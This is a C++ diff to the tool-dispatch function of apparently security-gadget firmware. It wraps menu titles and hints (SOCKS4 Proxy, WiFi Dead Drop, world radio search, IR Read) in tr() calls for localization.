 std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel& vm, AssetManager& assets) {
@@ -8553,15 +8566,15 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
     case ToolId::ListenTcp:
     case ToolId::ClientTcp:
     case ToolId::Telnet: return make_tcp_tool(vm, assets, id, st);
-    case ToolId::Socks4: return make_run(vm, assets, "SOCKS4 Proxy", socks4_worker(param));
-    case ToolId::LanWatch: return make_run(vm, assets, "LAN Watch", lan_watch_worker());
+    case ToolId::Socks4: return make_run(vm, assets, tr("SOCKS4 Proxy"), socks4_worker(param));
+    case ToolId::LanWatch: return make_run(vm, assets, tr("LAN Watch"), lan_watch_worker());
     case ToolId::PineapHunter: return make_pineap_hunter(vm, assets);
     case ToolId::OpenNetworks: return make_open_networks(vm, assets, st);
     case ToolId::ApDetail: return make_ap_detail(vm, assets, st);
     case ToolId::FileShare:
         return std::make_unique<screen::FileShareScreen>(vm, assets);
     case ToolId::DeadDrop:
-        return make_run(vm, assets, "WiFi Dead Drop", http_share_worker(ensure_subdir("dead-drop"), true, "Dead Drop"));
+        return make_run(vm, assets, tr("WiFi Dead Drop"), http_share_worker(ensure_subdir("dead-drop"), true, "Dead Drop"));
     case ToolId::Roku: return make_roku(vm, assets, st);
     case ToolId::HidRemote: return std::make_unique<screen::HidRemoteScreen>(vm, assets);
     case ToolId::UsbBadUsb:
@@ -8577,7 +8590,7 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
     case ToolId::Printer: return make_printer(vm, assets, st);
     case ToolId::UpnpList: return make_upnp_list(vm, assets);
     case ToolId::HoneyPot: return make_honeypot(vm, assets, st);
-    case ToolId::SshHint: return make_info(vm, assets, "SSH", "Use the launcher SSH client");
+    case ToolId::SshHint: return make_info(vm, assets, "SSH", tr("Use the launcher SSH client"));
     case ToolId::LootConsole: return make_loot_console(vm, assets, st);
     case ToolId::CheckHandshakes: return make_check_handshakes(vm, assets, st);
     case ToolId::NtlmClean: return make_ntlm_clean(vm, assets, st);
@@ -8648,11 +8661,11 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
 
     // --- Everyday apps -------------------------------------------------------------------
     case ToolId::Calculator:
-        return make_info(vm, assets, "Calculator", "Open Tools → Calculator");
+        return make_info(vm, assets, tr("Calculator"), tr("Open Tools > Calculator"));
     case ToolId::Elements: return make_elements(vm, assets, st);
     case ToolId::PocketCvss: return make_pocket_cvss(vm, assets, st);
     case ToolId::Dictionary:
-        return make_info(vm, assets, "Dictionary", "Open Tools → Dictionary");
+        return make_info(vm, assets, tr("Dictionary"), tr("Open Tools > Dictionary"));
     case ToolId::MediaPlayer: return make_media_player(vm, assets, st);
     case ToolId::WorldRadio: {
         if (st.name.empty() || st.name == "home") {
@@ -8660,10 +8673,10 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
         }
         if (st.name == "search") {
             std::vector<MenuEntry> e;
-            e.push_back({"By name", [&vm]() { nav(vm, ToolId::WorldRadio, "qname"); }, view::ICON_CH_DISCOVERY});
-            e.push_back({"By place", [&vm]() { nav(vm, ToolId::WorldRadio, "qplace"); }, view::ICON_PDA_WORLD});
-            e.push_back({"By tag", [&vm]() { nav(vm, ToolId::WorldRadio, "qtag"); }, view::ICON_BADGE_STAR});
-            e.push_back({"Country List",
+            e.push_back({tr("By name"), [&vm]() { nav(vm, ToolId::WorldRadio, "qname"); }, view::ICON_CH_DISCOVERY});
+            e.push_back({tr("By place"), [&vm]() { nav(vm, ToolId::WorldRadio, "qplace"); }, view::ICON_PDA_WORLD});
+            e.push_back({tr("By tag"), [&vm]() { nav(vm, ToolId::WorldRadio, "qtag"); }, view::ICON_BADGE_STAR});
+            e.push_back({tr("Country List"),
                          [&vm]() {
                              platform::world_radio_session_ensure();
                              auto& sess = platform::world_radio_session();
@@ -8671,17 +8684,17 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
                              nav(vm, ToolId::WorldRadio, "countries");
                          },
                          view::ICON_PDA_WORLD});
-            return make_options(vm, assets, "Search", std::move(e));
+            return make_options(vm, assets, tr("Search"), std::move(e));
         }
         if (st.name == "countries") {
             return std::make_unique<screen::WorldRadioScreen>(vm, assets, screen::WorldRadioMode::Countries);
         }
         if (st.name == "qname" || st.name == "qplace" || st.name == "qtag") {
             const std::string mode = st.name == "qname" ? "name" : st.name == "qplace" ? "place" : "tag";
-            const char* hint = mode == "name"    ? "Station name"
-                               : mode == "place" ? "Country or ISO2"
-                                                 : "Tag (jazz, news…)";
-            return make_prompt(vm, assets, "Search", hint, "", [&vm, mode](const std::string& q) {
+            const char* hint = mode == "name"    ? tr("Station name")
+                               : mode == "place" ? tr("Country or ISO2")
+                                                 : tr("Tag (jazz, news…)");
+            return make_prompt(vm, assets, tr("Search"), hint, "", [&vm, mode](const std::string& q) {
                 auto query = q;
                 while (!query.empty() && query.front() == ' ') query.erase(query.begin());
                 while (!query.empty() && query.back() == ' ') query.pop_back();
@@ -8717,14 +8730,14 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
         }
         return std::make_unique<screen::WorldRadioScreen>(vm, assets, screen::WorldRadioMode::Home);
     }
-    case ToolId::IButtonHint: return make_info(vm, assets, "iButton", "Needs a 1-Wire accessory.");
+    case ToolId::IButtonHint: return make_info(vm, assets, "iButton", tr("Needs a 1-Wire accessory."));
     case ToolId::FilesBrowser: return make_files_browser(vm, assets, st);
     case ToolId::FilesShareHint:
         return std::make_unique<screen::FileShareScreen>(vm, assets);
     case ToolId::IrUse: return make_ir_use(vm, assets, st);
     case ToolId::IrLearn: return make_ir_learn(vm, assets, st);
     case ToolId::IrBrowse: return make_ir_browse(vm, assets, st);
-    case ToolId::IrRead: return make_run(vm, assets, "IR Read", ir_read_worker());
+    case ToolId::IrRead: return make_run(vm, assets, tr("IR Read"), ir_read_worker());
     case ToolId::IrConfig: return make_ir_config(vm, assets, st);
     case ToolId::IrFavorites: return make_ir_favorites(vm, assets, st);
     case ToolId::TvBGone: return make_tv_b_gone(vm, assets, st);
